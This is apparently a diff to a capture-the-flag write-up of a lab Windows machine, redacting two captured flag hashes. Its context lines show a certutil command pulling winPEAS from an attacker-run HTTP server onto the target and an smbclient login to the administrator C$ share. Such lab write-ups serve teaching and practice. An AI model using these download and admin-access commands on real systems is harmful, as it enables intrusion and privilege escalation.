@@ -196,7 +196,7 @@ certutil -urlcache -split -f http://10.10.15.216:8000/winPEASx64.exe C:\Users\Pu
 
 ![Snapzy\_2026-12-31\_01-32-00\_613](/assets/img/notion/423eaafee12e803687cfef6a016c0ba9/Snapzy_2026-12-31_01-32-00_613.png){: w="853" h="211" }
 
-<code>3e7b102e78218e935bf3f4951fec21a3</code>
+<code>[FLAG REDACTED]</code>
 
 <div class="notion-blank"></div>
 
@@ -221,7 +221,7 @@ smbclient '//10.129.95.187/C$' -U 'ARCHETYPE/administrator'
 
 ![Snapzy\_2026-12-31\_01-34-57\_539](/assets/img/notion/423eaafee12e803687cfef6a016c0ba9/Snapzy_2026-12-31_01-34-57_539.png){: w="1677" h="520" }
 
-<code>b91ccec3305e98240082d4474b848528</code>
+<code>[FLAG REDACTED]</code>
 
 <div class="notion-blank"></div>
 
